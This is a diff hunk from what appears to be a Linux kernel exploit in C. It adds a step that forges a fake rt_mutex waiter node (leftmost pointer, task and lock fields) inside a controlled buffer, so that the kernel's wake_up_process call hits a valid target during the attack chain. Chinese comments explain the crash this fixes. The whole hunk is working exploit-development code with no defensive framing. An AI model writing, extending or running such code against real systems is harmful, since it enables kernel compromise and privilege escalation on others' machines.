@@ -2908,6 +2908,20 @@ static void stamp_waiter(void)
                     (unsigned long long)((uint64_t)g_task + (getenv("G12_CRED_REAL") ? 0x7f0ULL : 0x7f8ULL)));
                   mark(_cb9); }
             }
+            /* ★A634: 假 leftmost 独立成块（对任意分支都生效）。KP2087 证明：链能整条走完，
+             * 最后死在 chain+0x828 的 wake_up_process(top_waiter->task)，fault=0x8c8(=task->pi_lock)
+             * 而 task=NULL。top_waiter 就是 lock->waiters.rb_leftmost ⇒ 只要把 leftmost 指向页内假节点，
+             * 并把 假节点+0x30(task) 设成 g_task、假节点+0x38(lock) 设成真锁，唤醒就有合法目标。*/
+            if (getenv("G12_LM_FAKE2")) {
+                uint64_t _fk = _bufa + 0xA0UL;
+                *(uint64_t *)(buf + 0x40) = _fk;              /* lock->waiters.rb_leftmost */
+                *(uint64_t *)(buf + 0xA0) = _fk;              /* fake.pc 自指（黑、parent=self） */
+                *(uint64_t *)(buf + 0xD8) = _bufa + 0x28UL;   /* fake+0x38 = fake.lock = 真锁 */
+                *(uint64_t *)(buf + 0xD0) = (uint64_t)g_task; /* ★ fake+0x30 = fake.task = g_task */
+                { char _cbC[128]; snprintf(_cbC, sizeof _cbC, "lm-fake2b lmost=%llx task=%llx lock=%llx",
+                    (unsigned long long)_fk, (unsigned long long)g_task,
+                    (unsigned long long)(_bufa + 0x28UL)); mark(_cbC); }
+            }
         }
     }
 
